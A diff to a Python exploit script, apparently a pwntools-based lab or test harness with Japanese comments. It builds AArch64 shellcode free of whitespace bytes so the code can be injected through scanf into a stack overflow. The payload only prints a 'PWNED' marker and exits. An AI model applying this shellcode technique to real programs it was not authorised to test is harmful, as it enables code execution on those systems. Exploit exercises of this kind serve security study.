@@ -19,19 +19,21 @@ def run_level3_contrast() -> bool:
 
     # scanf("%s") を通すため、シェルコードに空白文字（0x09-0x0d, 0x20）を含めない。
     # x0=0 は eor、1 は add、exit(93) は write の x8=64 に 29 を足して作る。
-    sc = asm("""
-        adr x1, msg
-        eor x0, x0, x0
-        add x0, x0, #1
-        mov x2, #19
-        mov x8, #64
-        svc #0
-        add x8, x8, #29
-        eor x0, x0, x0
-        svc #0
-    msg:
-        .ascii "PWNED_STACK_AARCH64"
-    """)
+    # グローバルの arch に頼らない（import 順でアセンブラが変わる。T432）。
+    with context.local(arch="aarch64", os="linux"):
+        sc = asm("""
+            adr x1, msg
+            eor x0, x0, x0
+            add x0, x0, #1
+            mov x2, #19
+            mov x8, #64
+            svc #0
+            add x8, x8, #29
+            eor x0, x0, x0
+            svc #0
+        msg:
+            .ascii "PWNED_STACK_AARCH64"
+        """)
     if not clean(sc):
         log.failure("シェルコードに空白バイトが混ざっている")
         return False
